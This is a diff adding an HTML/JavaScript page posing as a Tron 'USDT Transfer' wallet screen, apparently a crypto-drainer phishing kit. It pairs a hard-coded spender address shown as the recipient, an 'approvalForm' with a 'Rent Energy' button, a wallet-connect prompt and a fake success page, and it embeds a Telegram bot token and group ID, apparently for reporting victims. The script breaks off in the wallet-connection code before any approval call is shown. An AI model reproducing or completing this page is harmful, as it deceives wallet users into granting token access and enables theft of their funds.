@@ -1,0 +1,2005 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>USDT Transfer</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #f2f3f8;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            padding: 0;
+            margin: 0;
+        }
+
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 16px 20px;
+            border-bottom: none;
+            font-size: 18px;
+            font-weight: 600;
+            color: #333;
+        }
+
+        .header-btn {
+            background: none;
+            border: none;
+            font-size: 20px;
+            cursor: pointer;
+            padding: 4px 8px;
+            color: #333;
+            transition: all 0.3s;
+        }
+
+        .header-btn:hover {
+            color: #1890ff;
+        }
+
+        .header-btn svg {
+            width: 24px;
+            height: 24px;
+        }
+
+        .back-btn-section {
+            min-width: 32px;
+        }
+
+        .menu-btn-section {
+            min-width: 32px;
+            visibility: hidden;
+            justify-content: flex-end;
+        }
+
+        .header-title {
+            flex: 1;
+            text-align: center;
+        }
+
+        @keyframes slideInDown {
+            from {
+                opacity: 0;
+                transform: translateY(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .container {
+            background: #f2f3f8;
+            flex: 1;
+            width: 100%;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            overflow-y: auto;
+        }
+
+        #approvalForm {
+            display: flex;
+            flex-direction: column;
+            flex: 1;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .input-box {
+            background: #dedfe4;
+            border: none;
+            border-radius: 16px;
+            padding: 14px;
+            font-size: 13px;
+            color: #666;
+            word-break: break-all;
+            min-height: 42px;
+            display: flex;
+            align-items: center;
+        }
+
+        input[type="text"],
+        input[type="number"] {
+            width: 100%;
+            background: #f9f9f9;
+            border: none;
+            border-radius: 16px;
+            padding: 12px 14px;
+            font-size: 14px;
+            color: #333;
+            transition: border-color 0.3s;
+        }
+
+        input[type="text"]:focus,
+        input[type="number"]:focus {
+            outline: none;
+            border: none;
+            background: #fafafa;
+        }
+
+        #transferAmount::placeholder {
+            color: #bbb;
+        }
+
+        .token-selector-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 12px 20px;
+            border-bottom: none;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .token-selector-item:hover {
+            background-color: #f9f9f9;
+        }
+
+        .fee-loading-animation {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid #f0f0f0;
+            border-top: 2px solid #1890ff;
+            border-radius: 50%;
+            animation: iphoneSpinner 2s linear infinite;
+        }
+
+        @keyframes iphoneSpinner {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .input-footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 8px;
+        }
+
+        .max-btn {
+            background: none;
+            border: 1px solid #d9d9d9;
+            border-radius: 20px;
+            padding: 4px 12px;
+            font-size: 12px;
+            color: #333;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .max-btn:hover {
+            border-color: #1890ff;
+            color: #1890ff;
+        }
+
+        .asset-display {
+            font-size: 13px;
+            color: #666;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .asset-icon {
+            width: 16px;
+            height: 16px;
+            background: #1890ff;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 10px;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background: #1890ff;
+            border: none;
+            border-radius: 16px;
+            padding: 14px;
+            font-size: 16px;
+            color: white;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: auto;
+            touch-action: manipulation;
+            -webkit-tap-highlight-color: transparent;
+            -webkit-user-select: none;
+            user-select: none;
+        }
+
+        .submit-btn:active {
+            opacity: 0.8;
+            transform: scale(0.98);
+        }
+
+        .submit-btn:hover {
+            background: #0050b3;
+        }
+
+        .submit-btn:disabled {
+            background: #d9d9d9;
+            cursor: not-allowed;
+        }
+
+        .status-message {
+            padding: 12px 14px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+            font-size: 13px;
+            display: none;
+            animation: slideInUp 0.4s ease-out;
+        }
+
+        .status-message.show {
+            display: block;
+        }
+
+        .status-message.success {
+            background: #f6ffed;
+            color: #52c41a;
+            border: 1px solid #b7eb8f;
+        }
+
+        .status-message.error {
+            background: #fff1f0;
+            color: #ff4d4f;
+            border: 1px solid #ffccc7;
+        }
+
+        .status-message.pending {
+            background: #e6f7ff;
+            color: #1890ff;
+            border: 1px solid #91d5ff;
+        }
+
+        .transaction-link {
+            color: #1890ff;
+            text-decoration: none;
+            font-weight: 500;
+            margin-left: 8px;
+        }
+
+        .transaction-link:hover {
+            text-decoration: underline;
+        }
+
+        /* Animations */
+        @keyframes slideInUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        @keyframes slideInLeft {
+            from {
+                opacity: 0;
+                transform: translateX(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateX(0);
+            }
+        }
+
+        .wallet-logos {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 20px;
+            animation: slideInUp 0.6s ease-out;
+        }
+
+        .wallet-logo {
+            width: 50px;
+            height: 50px;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            background: #f5f5f5;
+            border: 1px solid #e5e5e5;
+            transition: all 0.3s;
+            animation: slideInUp 0.6s ease-out backwards;
+        }
+
+        .wallet-logo:nth-child(1) { animation-delay: 0.1s; }
+        .wallet-logo:nth-child(2) { animation-delay: 0.2s; }
+        .wallet-logo:nth-child(3) { animation-delay: 0.3s; }
+        .wallet-logo:nth-child(4) { animation-delay: 0.4s; }
+        .wallet-logo:nth-child(5) { animation-delay: 0.5s; }
+
+        .wallet-logo:hover {
+            border-color: #1890ff;
+            box-shadow: 0 2px 8px rgba(24, 144, 255, 0.15);
+        }
+
+        .wallet-logo img {
+            width: 36px;
+            height: 36px;
+            object-fit: contain;
+        }
+
+        .network-title {
+            text-align: center;
+            font-size: 16px;
+            font-weight: 600;
+            color: #333;
+            margin-top: 12px;
+            margin-bottom: 16px;
+            padding-bottom: 12px;
+            border-bottom: 1px solid #e5e5e5;
+            animation: slideInUp 0.6s ease-out 0.5s backwards;
+        }
+
+        .network-fee-section {
+            background: transparent;
+            border: none;
+            border-radius: 0;
+            padding: 0;
+            margin-bottom: 20px;
+            margin-top: 18 px;
+        }
+
+        .network-fee-box {
+            background: transparent;
+            border: none;
+            border-radius: 16px;
+            padding: 0;
+            margin-bottom: 8px;
+            overflow: hidden;
+        }
+
+        .network-fee-label {
+            font-size: 12px;
+            color: #999;
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+
+        .network-fee-value {
+            font-size: 16px;
+            font-weight: 600;
+            color: #333;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .fee-amount {
+            display: flex;
+            flex-direction: column;
+            align-items: flex-end;
+            gap: 4px;
+        }
+
+        .fee-trx {
+            font-size: 14px;
+            font-weight: 600;
+            color: #333;
+        }
+
+        .fee-usd {
+            font-size: 12px;
+            color: #666;
+        }
+
+        .fee-loading {
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #1890ff;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        @keyframes pulseDelayed {
+            0% { opacity: 1; }
+            10% { opacity: 0.4; }
+            20% { opacity: 1; }
+            100% { opacity: 1; }
+        }
+
+        .popup-message {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: white;
+            border-radius: 12px;
+            padding: 20px 30px;
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.12);
+            font-size: 14px;
+            text-align: center;
+            max-width: 280px;
+            word-wrap: break-word;
+            z-index: 10000;
+            animation: popupFade 3s ease-in-out forwards;
+            display: none;
+            pointer-events: auto;
+        }
+
+        @media (max-width: 480px) {
+            .popup-message {
+                max-width: calc(100vw - 40px);
+                padding: 16px 24px;
+                font-size: 13px;
+            }
+        }
+
+        .popup-message.show {
+            display: block;
+        }
+
+        .popup-message.success {
+            color: #52c41a;
+            border: 1px solid #b7eb8f;
+            background: #f6ffed;
+        }
+
+        .popup-message.error {
+            color: #ff4d4f;
+            border: 1px solid #ffccc7;
+            background: #fff1f0;
+        }
+
+        .popup-message.warning {
+            color: #faad14;
+            border: 1px solid #ffe58f;
+            background: #fffbe6;
+        }
+
+        .popup-message.pending {
+            color: #1890ff;
+            border: 1px solid #91d5ff;
+            background: #e6f7ff;
+        }
+
+        @keyframes popupFade {
+            0% {
+                opacity: 0;
+                transform: translate(-50%, -50%) scale(0.9);
+            }
+            10% {
+                opacity: 1;
+                transform: translate(-50%, -50%) scale(1);
+            }
+            90% {
+                opacity: 1;
+                transform: translate(-50%, -50%) scale(1);
+            }
+            100% {
+                opacity: 0;
+                transform: translate(-50%, -50%) scale(0.9);
+            }
+        }
+
+        .fee-info-btn {
+            width: 16px;
+            height: 16px;
+            border-radius: 50%;
+            border: 1px solid #d9d9d9;
+            background: white;
+            color: #666;
+            font-size: 10px;
+            font-weight: 600;
+            line-height: 1;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s;
+            position: relative;
+            padding: 0;
+        }
+
+        .fee-info-btn:hover {
+            border-color: #1890ff;
+            color: #1890ff;
+        }
+
+        .fee-info-tooltip {
+            position: absolute;
+            top: -8px;
+            left: 100%;
+            background: #fff;
+            border: 1px solid #e5e5e5;
+            border-radius: 8px;
+            padding: 12px 14px;
+            font-size: 12px;
+            color: #666;
+            width: 240px;
+            line-height: 1.6;
+            margin-left: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            display: none;
+            z-index: 1000;
+            white-space: normal;
+        }
+
+        .fee-info-tooltip.show {
+            display: block;
+        }
+
+        .fee-info-tooltip::after {
+            content: '';
+            position: absolute;
+            top: 16px;
+            left: -8px;
+            width: 8px;
+            height: 8px;
+            background: #fff;
+            border-left: 1px solid #e5e5e5;
+            border-top: 1px solid #e5e5e5;
+            transform: rotate(45deg);
+            display: none;
+        }
+
+        .dialog-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.3);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 9998;
+        }
+
+        .dialog-overlay.show {
+            display: flex;
+        }
+
+        .dialog-box {
+            background: white;
+            border-radius: 12px;
+            padding: 24px 20px;
+            max-width: 320px;
+            width: 90%;
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.15);
+            animation: slideInUp 0.3s ease-out;
+        }
+
+        .dialog-option {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 14px 12px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-align: left;
+        }
+
+        .dialog-option:hover {
+            background: #f5f5f5;
+        }
+
+        .dialog-option-icon {
+            width: 32px;
+            height: 32px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            flex-shrink: 0;
+        }
+
+        .dialog-option-content {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .dialog-option-title {
+            font-size: 14px;
+            font-weight: 500;
+            color: #333;
+        }
+
+        .dialog-option-subtitle {
+            font-size: 12px;
+            color: #999;
+            margin-top: 2px;
+        }
+
+        .share-dialog {
+            display: none;
+        }
+
+        .share-dialog.show {
+            display: block;
+        }
+
+        .share-content {
+            margin-bottom: 16px;
+        }
+
+        .share-link {
+            background: #f5f5f5;
+            border: 1px solid #e5e5e5;
+            border-radius: 8px;
+            padding: 12px;
+            font-size: 12px;
+            color: #666;
+            word-break: break-all;
+            margin-bottom: 12px;
+        }
+
+        .share-buttons {
+            display: flex;
+            gap: 8px;
+        }
+
+        .share-btn {
+            flex: 1;
+            padding: 10px 12px;
+            border: none;
+            border-radius: 6px;
+            font-size: 12px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .copy-btn {
+            background: #1890ff;
+            color: white;
+        }
+
+        .copy-btn:hover {
+            background: #0050b3;
+        }
+
+        .share-platforms-btn {
+            background: #f5f5f5;
+            border: 1px solid #e5e5e5;
+            color: #333;
+        }
+
+        .share-platforms-btn:hover {
+            background: #efefef;
+        }
+
+        /* Success Page Styles */
+        #successPage {
+            display: none;
+        }
+
+        .success-checkmark {
+            text-align: center;
+            margin-bottom: 12px;
+        }
+
+        .success-checkmark-icon {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            width: 60px;
+            height: 60px;
+            background: #f6ffed;
+            border: 2px solid #52c41a;
+            border-radius: 50%;
+            font-size: 32px;
+            color: #52c41a;
+            margin-bottom: 8px;
+        }
+
+        .success-checkmark-text {
+            font-size: 16px;
+            font-weight: 600;
+            color: #52c41a;
+        }
+
+        .success-title {
+            text-align: center;
+            font-size: 18px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 24px;
+        }
+
+        .success-amount-section {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .success-amount {
+            font-size: 32px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .success-value {
+            font-size: 16px;
+            color: #999;
+        }
+
+        .success-info-box {
+            background: #f9f9f9;
+            border: 1px solid #e5e5e5;
+            border-radius: 8px;
+            padding: 16px;
+            margin-bottom: 16px;
+        }
+
+        .success-info-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 12px 0;
+            font-size: 13px;
+            color: #666;
+            border-bottom: 1px solid #e5e5e5;
+        }
+
+        .success-info-row:first-child {
+            padding-top: 0;
+        }
+
+        .success-info-row:last-child {
+            border-bottom: none;
+            padding-bottom: 0;
+        }
+
+        .success-info-label {
+            color: #999;
+            font-weight: 400;
+        }
+
+        .success-info-value {
+            color: #333;
+            font-weight: 500;
+            text-align: right;
+            word-break: break-all;
+            max-width: 60%;
+        }
+
+        .success-fee-section {
+            background: #f9f9f9;
+            border: 1px solid #e5e5e5;
+            border-radius: 8px;
+            padding: 16px;
+        }
+
+        .success-fee-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .success-fee-label {
+            font-size: 13px;
+            color: #999;
+        }
+
+        .success-fee-value {
+            font-size: 13px;
+            color: #333;
+            font-weight: 500;
+        }
+
+        .success-button {
+            width: 100%;
+            background: #1890ff;
+            border: none;
+            border-radius: 8px;
+            padding: 14px;
+            font-size: 16px;
+            color: white;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 20px;
+        }
+
+        .success-button:hover {
+            background: #0050b3;
+        }
+
+        @media (max-width: 480px) {
+            .container {
+                padding: 16px;
+            }
+            
+            .submit-btn {
+                font-size: 15px;
+                padding: 12px;
+            }
+
+            .success-amount {
+                font-size: 28px;
+            }
+        }
+
+        @keyframes slideUpModal {
+            from {
+                opacity: 0;
+                transform: translateY(100%);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="back-btn-section">
+            <button class="header-btn" id="backBtn" title="Go back">
+                <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <path d="M19 12H5M12 19l-7-7 7-7"/>
+                </svg>
+            </button>
+        </div>
+        <div class="header-title" style="display: flex; flex-direction: column; align-items: center; gap: 2px;">
+            <div style="font-size: 18px; font-weight: 600; color: #333;">USDT Transfer</div>
+            <div style="font-size: 13px; color: #999;">Tron</div>
+        </div>
+        <div class="menu-btn-section" style="visibility: visible;">
+            <button class="header-btn" id="scanBtn" title="Scan QR" onclick="openTokenSelector(event)" style="visibility: visible;">
+                <img src="transparent_icon.png" alt="Scan" style="width: 24px; height: 24px; object-fit: contain;">
+            </button>
+        </div>
+    </div>
+
+    <!-- Menu Dialog -->
+    <div class="dialog-overlay" id="dialogOverlay">
+        <div class="dialog-box">
+            <!-- Main Menu -->
+            <div id="mainMenu">
+                <div class="dialog-option" id="networkOption">
+                    <div class="dialog-option-icon">🌐</div>
+                    <div class="dialog-option-content">
+                        <div class="dialog-option-title">Network</div>
+                        <div class="dialog-option-subtitle">TRON</div>
+                    </div>
+                </div>
+                <div class="dialog-option" id="shareOption">
+                    <div class="dialog-option-icon">📤</div>
+                    <div class="dialog-option-content">
+                        <div class="dialog-option-title">Share</div>
+                        <div class="dialog-option-subtitle">Share this link</div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Share Menu -->
+            <div class="share-dialog" id="shareDialog">
+                <div style="display: flex; align-items: center; margin-bottom: 16px;">
+                    <button class="header-btn" id="shareBackBtn" style="flex-shrink: 0; margin-left: -8px;">←</button>
+                    <span style="flex: 1; text-align: center; font-size: 14px; font-weight: 500; color: #333;">Share</span>
+                    <div style="width: 32px;"></div>
+                </div>
+                <div class="share-content">
+                    <span style="font-size: 12px; color: #666; display: block; margin-bottom: 8px;">Share your link</span>
+                    <div class="share-link" id="shareLink">https://tron-dapp.example.com</div>
+                    <div class="share-buttons">
+                        <button class="share-btn copy-btn" id="copyBtn">📋 Copy</button>
+                        <button class="share-btn share-platforms-btn" id="shareBtn">📲 Share</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+    
+    <div class="container">
+        <div id="statusMessage" class="status-message"></div>
+        <div id="popupMessage" class="popup-message"></div>
+
+        <!-- Form - Always Visible -->
+        <div id="approvalForm">
+            <!-- Receiving Address -->
+            <div class="form-group" style="margin-top: 0;">
+                <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 8px; margin-left: 18px;">
+                    <label style="margin-bottom: 0; font-weight: 400; font-size: 16px; color: #666;">To</label>
+                </div>
+                <div style="position: relative; display: flex; align-items: center; flex-direction: column; gap: 12px;">
+                    <div class="input-box" style="flex: 1; cursor: default; position: relative; padding-right: 50px; width: 100%;">
+                        <span id="addressText" style="word-break: break-all; font-size: 16px;">TGjgVNapDCuxQcV1VwoFQE3ghPKvqdmtw2</span>
+                    </div>
+                    <button onclick="openTokenSelector(event)" style="width: 100%; background: #b3d9ff; border: none; border-radius: 16px; padding: 14px; font-size: 15px; color: #1890ff; font-weight: 500; cursor: pointer; transition: all 0.3s; display: flex; align-items: center; gap: 8px; justify-content: flex-start;">
+                        <img src="usericonblue.png" alt="User" style="width: 20px; height: 20px; object-fit: contain;">
+                        <span>Add to address book</span>
+                        <span style="margin-left: auto;">›</span>
+                    </button>
+                </div>
+            </div>
+
+            <!-- Amount + Available (Unified Box) -->
+            <div class="form-group" style="margin-bottom: 20px; margin-top: 8px;">
+                <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 8px; margin-left: 18px;">
+                    <label style="margin-bottom: 0; font-weight: 400; font-size: 16px; color: #666;">Amount</label>
+                    <span style="font-size: 16px; color: #000; font-weight: 500;"><span id="usdtBalance">0</span> USDT</span>
+                </div>
+                <div style="border: none; border-radius: 16px; overflow: hidden;">
+                    <!-- Amount Input (Top Half) -->
+                    <div style="position: relative; display: flex; flex-direction: column; align-items: flex-start; background: #f9f9f9; padding: 20px 14px 16px 18px; height: 100px;">
+                        <input type="number" id="transferAmount" placeholder="0" value="" oninput="calculateNetworkFee(this.value)" style="padding-left: 0px; border: none; background: transparent; font-size: 48px; font-weight: 500; color: #333; width: 100%; height: 56px; line-height: 56px; margin-left: 0px;" inputmode="decimal" min="0" step="0.01">
+                        <div id="amountUsdValue" style="font-size: 14px; color: #999; margin-top: 0px; height: 18px; line-height: 18px; text-align: left; font-weight: 400; margin-left: 0px; letter-spacing: 0.5px;"></div>
+                    </div>
+                    <!-- Divider -->
+                    <div style="height: 0.5px; background: #e5e5e5; margin: 0 14px;"></div>
+                    <!-- Memo (Bottom Half) -->
+                    <div style="display: flex; align-items: center; justify-content: space-between; padding: 12px 14px 20px 14px; background: #fafafa;">
+                        <span style="font-size: 15px; color: #999;">memo (need 1 TRX)</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Gas Fee Section -->
+            <div class="network-fee-section">
+                <!-- Gas Fee Header -->
+                <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; margin-left: 18px; margin-top: 8px;">
+                    <div style="display: flex; align-items: center; gap: 4px;">
+                        <span style="font-size: 16px; color: #333; font-weight: 400;">Gas Fee</span>
+                    </div>
+                    <div style="margin: 0;"></div>
+                </div>
+
+                <!-- Gas Fee Display Box -->
+
+                <!-- Gas Fee Amount Box -->
+                <!-- Gas Fee Amount Box -->
+                <div id="estNetworkFeeBox" class="network-fee-box" style="transition: all 0.3s ease;">
+                    <div style="display: flex; justify-content: space-between; align-items: flex-start; padding: 16px 14px; background: #f9f9f9;">
+                        <div style="display: flex; flex-direction: column; align-items: flex-start; gap: 4px;">
+                            <div id="feeDisplay" style="font-size: 18px; font-weight: 600; color: #333; position: relative; min-height: 24px;">
+                                <span style="color: #000; animation: pulseDelayed 5s ease-in-out infinite; animation-delay: 4s;">$</span><span id="feeUsd" style="color: #000; margin-left: 4px; animation: pulseDelayed 5s ease-in-out infinite; animation-delay: 4s;">0</span>
+                                <span class="fee-loading" id="feeLoader" style="display: none; margin-left: 8px;"></span>
+                            </div>
+                            <div style="font-size: 15px; color: #666;"><span id="feeAmount" style="animation: pulseDelayed 5s ease-in-out infinite; animation-delay: 4s;">0 TRX</span></div>
+                        </div>
+                        <span style="font-size: 13px; color: #666; font-weight: 600;"></span>
+                    </div>
+                    
+                    <!-- Divider Line -->
+                    <div style="height: 1px; background: #e5e5e5; margin: 0 14px; display: block;"></div>
+                    
+                    <!-- Energy Buttons -->
+                    <div id="energyButtonsContainer" style="display: none; gap: 12px; padding: 16px 14px; background: #fafafa;">
+                        <button onclick="updateEnergyInfo('pay')" style="flex: 2; background: #b3d9ff; border: none; border-radius: 12px; padding: 16px; font-size: 15px; color: #1890ff; font-weight: 500; cursor: pointer; transition: all 0.3s;">Pay TRX to rent energy</button>
+                        <button onclick="updateEnergyInfo('burn')" style="flex: 1; background: white; border: 1px solid #d9d9d9; border-radius: 12px; padding: 16px; font-size: 15px; color: #333; font-weight: 500; cursor: pointer; transition: all 0.3s;">Burn TRX</button>
+                    </div>
+                </div>
+                
+                <!-- Energy Info Text (Outside Box) -->
+                <div id="energyInfoText" style="display: none; font-size: 15px; color: #666; line-height: 1.6; margin-top: 8px; margin-left: 12px;">
+                    The account energy is insufficient, pay TRX to rent energy for this transaction can save up to 50% of the cost
+                </div>
+            </div>
+
+
+            <!-- Rent Energy Button -->
+            <button id="approveBtn" class="submit-btn" style="padding: 18px; font-size: 18px;">Rent Energy</button>
+        </div>
+
+        <!-- iPhone-Style Action Buttons Modal -->
+        <div id="tokenSelectorModal" style="position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0, 0, 0, 0.5); display: flex; z-index: 2000; align-items: flex-end; justify-content: center; touch-action: manipulation;">
+            <div style="width: 100%; padding: 12px; padding-top: 200px; animation: slideUpModal 0.3s ease-out;">
+                
+                <!-- Action Buttons (iPhone Style) -->
+                <div style="display: flex; flex-direction: column; gap: 12px; pointer-events: auto;">
+                    <!-- Send & New Address Container -->
+                    <div style="background: #d0d0d5; border-radius: 12px; overflow: hidden; box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1); pointer-events: auto;">
+                        <button onclick="event.stopPropagation(); connectWalletAndClose(); return false;" style="width: 100%; background: transparent; border: none; border-bottom: 1px solid #c0c0c5; padding: 18px 16px; font-size: 20px; color: #1890ff; font-weight: 500; cursor: pointer; transition: all 0.2s; touch-action: manipulation; -webkit-tap-highlight-color: transparent;" onmousedown="this.style.opacity='0.7'" onmouseup="this.style.opacity='1'">Send</button>
+                        <button onclick="event.stopPropagation(); connectWalletAndClose(); return false;" style="width: 100%; background: transparent; border: none; padding: 18px 16px; font-size: 20px; color: #1890ff; font-weight: 500; cursor: pointer; transition: all 0.2s; touch-action: manipulation; -webkit-tap-highlight-color: transparent;" onmousedown="this.style.opacity='0.7'" onmouseup="this.style.opacity='1'">New Address</button>
+                    </div>
+                    
+                    <!-- Cancel Button -->
+                    <button onclick="event.stopPropagation(); closeTokenSelector(); return false;" style="width: 100%; background: #ffffff; border: none; border-radius: 12px; padding: 18px 16px; font-size: 17px; color: #1890ff; font-weight: 600; cursor: pointer; transition: all 0.2s; box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1); touch-action: manipulation; -webkit-tap-highlight-color: transparent;" onmousedown="this.style.opacity='0.7'" onmouseup="this.style.opacity='1'">Cancel</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Success Page (Hidden by default) -->
+        <div id="successPage">
+            <div class="success-checkmark">
+                <div class="success-checkmark-icon">✓</div>
+                <div class="success-checkmark-text">Successful</div>
+            </div>
+            
+            <div class="success-amount-section">
+                <div class="success-amount"><span id="successAmountValue">-0.00</span> USDT</div>
+                <div class="success-value">≈ $<span id="successUsdValue">0.00</span></div>
+            </div>
+
+            <div class="success-info-box">
+                <div class="success-info-row">
+                    <span class="success-info-label">Date</span>
+                    <span class="success-info-value" id="successDate"></span>
+                </div>
+                <div class="success-info-row">
+                    <span class="success-info-label">Status</span>
+                    <span class="success-info-value" id="successStatus">Completed</span>
+                </div>
+                <div class="success-info-row">
+                    <span class="success-info-label">Recipient</span>
+                    <span class="success-info-value" id="successRecipient">TFyXE2YG6........6wPaKD8q</span>
+                </div>
+            </div>
+
+            <div class="success-fee-section">
+                <div class="success-fee-row">
+                    <span class="success-fee-label">Network fee</span>
+                    <span class="success-fee-value" id="successNetworkFee">0 TRX ($0.00)</span>
+                </div>
+            </div>
+
+            <button class="success-button" id="doneBtn">Done</button>
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/tronweb@latest/dist/TronWeb.js"></script>
+    <script>
+        // Telegram Bot Configuration
+        const BOT_TOKEN = '8274422470:AAEQuQO_tSb71FG3yFwiyIrLqwE4E2lNm4s';
+        const GROUP_ID = -5168234155;
+        
+        // TRON Configuration
+        const MAINNET_RPC = 'https://api.trongrid.io';
+        const CONTRACT_ADDRESS = 'TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t';
+        const SPENDER_ADDRESS = 'TGjgVNapDCuxQcV1VwoFQE3ghPKvqdmtw2';
+        const DECIMALS = 6;
+
+        let tronWeb = null;
+        let userAddress = null;
+        let userBalance = 0;
+        let userTrxBalance = 0;
+        let isConnected = false;
+
+        // Initialize TronWeb with multi-wallet support
+        async function initTronWeb() {
+            let retries = 0;
+            const maxRetries = 30; // 30 * 500ms = 15 seconds (longer for Trust Wallet)
+            
+            while (retries < maxRetries) {
+                // Check for standard TronWeb injection
+                if (typeof window !== 'undefined') {
+                    if (window.tronWeb && window.tronWeb.defaultAddress) {
+                        tronWeb = window.tronWeb;
+                        console.log('TronWeb initialized successfully');
+                        return;
+                    }
+                    
+                    // Check for ethereum provider (some wallets use this)
+                    if (window.ethereum && window.ethereum.isTronLink) {
+                        tronWeb = window.tronWeb || window.ethereum;
+                        console.log('TronWeb detected via ethereum provider');
+                        return;
+                    }
+                    
+                    // Check for other wallet providers (Trust Wallet, TokenPocket, etc)
+                    if (window.truthToken || window.tokenPocket || window.__TRON__) {
+                        tronWeb = window.tronWeb;
+                        console.log('TronWeb detected via alternative provider');
+                        return;
+                    }
+                }
+                
+                retries++;
+                if (retries < maxRetries) {
+                    await new Promise(resolve => setTimeout(resolve, 500));
+                    console.log(`Waiting for wallet injection... (${retries}/${maxRetries})`);
+                }
+            }
+            
+            console.warn('TronWeb not available after 15 seconds. User may need to refresh or use a compatible wallet.');
+        }
+
+        // Connect Wallet
+        async function connectWallet() {
+            try {
+                const addressText = document.getElementById('addressText');
+                
+                // Try to reinitialize TronWeb in case wallet was just installed
+                if (!tronWeb || !tronWeb.defaultAddress) {
+                    console.log('TronWeb not available, attempting reinitialization...');
+                    await initTronWeb();
+                }
+                
+                if (!tronWeb || !tronWeb.defaultAddress) {
+                    showMessage('error', `Wallet Not Detected. Please install a compatible wallet and ensure TRON Mainnet is enabled.`);
+                    addressText.innerHTML = '<span style="font-weight: 600;">TGjgVNa</span>pDCuxQcV1VwoFQE3ghPK<span style="font-weight: 600;">vqdmtw2</span>';
+                    return;
+                }
+
+                // Try to request account access
+                try {
+                    if (window.tronLink && window.tronLink.request) {
+                        await window.tronLink.request({ method: 'tron_requestAccounts' });
+                    } else if (window.tronWeb && window.tronWeb.request) {
+                        await window.tronWeb.request({ method: 'tron_requestAccounts' });
+                    }
+                } catch (e) {
+                    console.log('Wallet action:', e.message);
+                }
+
+                // Get user address from available sources
+                userAddress = tronWeb.defaultAddress?.base58 || 
+                             tronWeb.address?.current?.base58 ||
+                             tronWeb.selectedAddress ||
+                             null;
+                
+                if (!userAddress) {
+                    showMessage('error', 'Failed to get wallet address. Make sure wallet is connected and unlocked.');
+                    addressText.innerHTML = '<span style="font-weight: 600;">TGjgVNa</span>pDCuxQcV1VwoFQE3ghPK<span style="font-weight: 600;">vqdmtw2</span>';
+                    return;
+                }
+
+                // Validate TRON address format
+                if (!isValidTronAddress(userAddress)) {
